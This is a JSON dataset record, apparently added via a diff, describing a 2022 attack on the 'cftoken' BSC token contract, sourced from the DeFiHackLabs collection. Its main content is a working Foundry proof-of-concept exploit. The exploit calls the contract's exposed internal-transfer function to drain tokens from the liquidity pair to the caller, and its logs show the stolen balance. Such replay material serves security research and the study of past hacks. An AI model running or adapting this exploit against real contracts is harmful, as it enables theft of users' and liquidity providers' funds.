@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20220401_cftoken",
+  "slug": "cftoken_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "cftoken",
+  "attack_date": "2022-04-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "cftoken - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// source\n// https://mp.weixin.qq.com/s/_7vIlVBI9g9IgGpS9OwPIQ\n// attack tx: 0xc7647406542f8f2473a06fea142d223022370aa5722c044c2b7ea030b8965dd0\n// test result\n\n// > forge test --contracts ./src/cftoken_exp.sol -vv\n// [⠘] Compiling...\n// No files changed, compilation skipped\n\n// Running 2 tests for test/Counter.t.sol:CounterTest\n// [PASS] testIncrement() (gas: 28334)\n// [PASS] testSetNumber(uint256) (runs: 256, μ: 27476, ~: 28409)\n// Test result: ok. 2 passed; 0 failed; finished in 16.14ms\n\n// Running 1 test for src/cftoken_exp.sol:ContractTest\n// [PASS] testExploit() (gas: 86577)\n// Logs:\n//   Before exploit, cftoken balance:: 0\n//   After exploit, cftoken balance:: 930000000000000000000\n\n// Test result: ok. 1 passed; 0 failed; finished in 9.72s%\n\ncontract ContractTest is Test {\n    address private cftoken = 0x8B7218CF6Ac641382D7C723dE8aA173e98a80196;\n    address private cfpair = 0x7FdC0D8857c6D90FD79E22511baf059c0c71BF8b;\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 16_841_980); //fork bsc at block 16841980\n    }\n\n    function testExploit() public {\n        emit log_named_uint(\"Before exploit, cftoken balance:\", ICFToken(cftoken).balanceOf(address(msg.sender)));\n\n        ICFToken(cftoken)._transfer(cfpair, payable(msg.sender), 1_000_000_000_000_000_000_000);\n\n        emit log_named_uint(\"After exploit, cftoken balance:\", ICFToken(cftoken).balanceOf(address(msg.sender)));\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-04/cftoken_exp.sol",
+    "is_unlisted": true
+  }
+}
